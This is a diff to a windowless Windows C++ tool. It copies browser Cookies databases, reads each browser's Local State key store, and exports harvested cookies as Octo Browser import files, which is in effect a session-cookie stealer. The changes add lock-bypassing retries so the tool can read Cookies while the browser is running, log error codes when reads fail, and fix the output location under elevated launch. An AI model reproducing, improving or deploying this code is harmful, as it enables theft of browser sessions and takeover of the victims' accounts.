@@ -14,9 +14,9 @@
 //
 //  Nothing is uploaded - every payload is written to disk instead:
 //
-//    output/<BROWSER>/<profile>/Cookies                  raw database copy
-//    output/browser-data/<X-Id>                          one file per payload
-//    output/browser-data/octo/<BROWSER>_<profile>.json    Octo Browser import file
+//    output/lite/<BROWSER>/<profile>/Cookies            raw database copy
+//    output/lite/browser-data/<X-Id>                    one file per payload
+//    output/lite/browser-data/octo/<BROWSER>_<profile>.json  Octo import file
 //
 //  Build: build.bat (mingw64 g++, static, windowless).
 // ============================================================================
@@ -90,6 +90,30 @@ static std::string where(uintptr_t addr) {
     return name + "+0x" + hex64(addr - (uintptr_t)mbi.AllocationBase);
 }
 
+// Everything lands in `<exe dir>\output\lite`.  An elevated launch can inherit
+// an unrelated working directory (System32), so the executable's own location is
+// the only stable anchor.
+static fs::path g_outputRoot;
+
+static fs::path exeDir() {
+    wchar_t buf[MAX_PATH * 4]{};
+    DWORD n = GetModuleFileNameW(nullptr, buf, (DWORD)(sizeof(buf) / sizeof(buf[0])));
+    if (n == 0 || n >= sizeof(buf) / sizeof(buf[0])) return {};
+    return fs::path(std::wstring(buf, n)).parent_path();
+}
+
+static fs::path resolveOutputRoot() {
+    fs::path base = exeDir();
+    if (!base.empty()) {
+        std::error_code ec;
+        fs::path out = base / "output" / "lite";
+        fs::create_directories(out / "browser-data", ec);
+        if (!ec) return out;
+    }
+    std::error_code ec;
+    return fs::current_path(ec) / "output" / "lite";
+}
+
 static LONG WINAPI crashFilter(EXCEPTION_POINTERS* ep) {
     std::string text = "crash code=" + hex32(ep->ExceptionRecord->ExceptionCode) +
                        " at " + where((uintptr_t)ep->ExceptionRecord->ExceptionAddress) + "\r\n";
@@ -97,9 +121,10 @@ static LONG WINAPI crashFilter(EXCEPTION_POINTERS* ep) {
         text += " param" + std::to_string(i) + "=" +
                 hex64((uintptr_t)ep->ExceptionRecord->ExceptionInformation[i]) + "\r\n";
 
-    fs::path file = fs::current_path() / "output" / "browser-data" / "crash.txt";
-    HANDLE h = CreateFileW(file.c_str(), GENERIC_WRITE, FILE_SHARE_READ, nullptr,
-                           CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, nullptr);
+    fs::path base = g_outputRoot.empty() ? fs::current_path() / "output" : g_outputRoot;
+    HANDLE h = CreateFileW((base / "browser-data" / "crash.txt").c_str(), GENERIC_WRITE,
+                           FILE_SHARE_READ, nullptr, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL,
+                           nullptr);
     if (h != INVALID_HANDLE_VALUE) {
         DWORD w = 0;
         WriteFile(h, text.data(), (DWORD)text.size(), &w, nullptr);
@@ -140,11 +165,28 @@ static bool isRegularFile(const fs::path& p) {
     return !ec && fs::is_regular_file(p, ec);
 }
 
-static bool readWholeFile(const fs::path& p, Bytes& out) {
-    HANDLE h = CreateFileW(p.c_str(), GENERIC_READ,
-                           FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
-                           nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
-    if (h == INVALID_HANDLE_VALUE) return false;
+// A running browser holds `Cookies` open with an exclusive share mode, so both
+// reading and copying fail with ERROR_SHARING_VIOLATION until it lets go.  A few
+// short retries ride out the moment it reopens the handle after a transaction.
+static const int   kLockRetries     = 8;
+static const DWORD kLockRetrySleep  = 40;   // ms, ~320 ms worst case
+
+static bool readWholeFile(const fs::path& p, Bytes& out, DWORD* lastError = nullptr) {
+    HANDLE h = INVALID_HANDLE_VALUE;
+    DWORD err = 0;
+    for (int attempt = 0; attempt < kLockRetries; ++attempt) {
+        h = CreateFileW(p.c_str(), GENERIC_READ,
+                        FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                        nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
+        if (h != INVALID_HANDLE_VALUE) break;
+        err = GetLastError();
+        if (err != ERROR_SHARING_VIOLATION) break;
+        Sleep(kLockRetrySleep);
+    }
+    if (h == INVALID_HANDLE_VALUE) {
+        if (lastError) *lastError = err;
+        return false;
+    }
 
     LARGE_INTEGER size{};
     if (!GetFileSizeEx(h, &size) || size.QuadPart < 0 || size.QuadPart > (LONGLONG)0x40000000) {
@@ -201,8 +243,13 @@ static bool copyFileRaw(const fs::path& src, const fs::path& dst) {
     std::error_code ec;
     fs::create_directories(dst.parent_path(), ec);
     if (ec) return false;
-    fs::copy_file(src, dst, fs::copy_options::overwrite_existing, ec);
-    return !ec;
+    for (int attempt = 0; attempt < kLockRetries; ++attempt) {
+        ec.clear();
+        fs::copy_file(src, dst, fs::copy_options::overwrite_existing, ec);
+        if (!ec) return true;
+        Sleep(kLockRetrySleep);
+    }
+    return false;
 }
 
 // ============================================================================
@@ -1098,9 +1145,10 @@ static void loadKeyStore(const std::string& browser, const fs::path& localState,
     std::string logId = idSafe(browser, false) + "_LocalState";
 
     Bytes raw;
-    if (!readWholeFile(localState, raw)) {
+    DWORD readErr = 0;
+    if (!readWholeFile(localState, raw, &readErr)) {
         sysNotes += " ls-not-read";
-        dbgLine(dbg, "raw:denied:" + logId);
+        dbgLine(dbg, "raw:denied:" + logId + ":" + hex32(readErr));
         return;
     }
     dbgLine(dbg, "raw:" + logId + ":" + std::to_string(raw.size()));
@@ -1339,8 +1387,10 @@ static void processCookies(const std::string& browser, const std::string& profil
                            PayloadSink& sink) {
     std::string logId = browser + "_Cookies";
     Bytes file;
-    if (!readWholeFile(dbPath, file)) {
-        dbgLine(dbg, "raw:denied:" + idSafe(browser + "_" + profile + "_Cookies", true));
+    DWORD readErr = 0;
+    if (!readWholeFile(dbPath, file, &readErr)) {
+        dbgLine(dbg, "raw:denied:" + idSafe(browser + "_" + profile + "_Cookies", true) +
+                     ":" + hex32(readErr));
         return;
     }
     dbgLine(dbg, "raw:" + logId + ":" + std::to_string(file.size()));
@@ -1751,8 +1801,8 @@ int main() {
         randomSeed();
         SetUnhandledExceptionFilter(crashFilter);
 
-        fs::path cwd = fs::current_path();
-        fs::path outputRoot = cwd / "output";
+        fs::path outputRoot = resolveOutputRoot();
+        g_outputRoot = outputRoot;
 
         PayloadSink sink;
         sink.root = outputRoot / "browser-data";
@@ -1808,12 +1858,10 @@ int main() {
 
     } catch (const std::exception& e) {
         std::string msg = std::string("exception: ") + e.what();
-        fs::path dir = fs::current_path() / "output" / "browser-data";
-        writeWholeFile(dir / "crash.txt", msg);
+        writeWholeFile(g_outputRoot / "browser-data" / "crash.txt", msg);
         return 1;
     } catch (...) {
-        fs::path dir = fs::current_path() / "output" / "browser-data";
-        writeWholeFile(dir / "crash.txt", std::string("unknown exception"));
+        writeWholeFile(g_outputRoot / "browser-data" / "crash.txt", std::string("unknown exception"));
         return 1;
     }
     return 0;
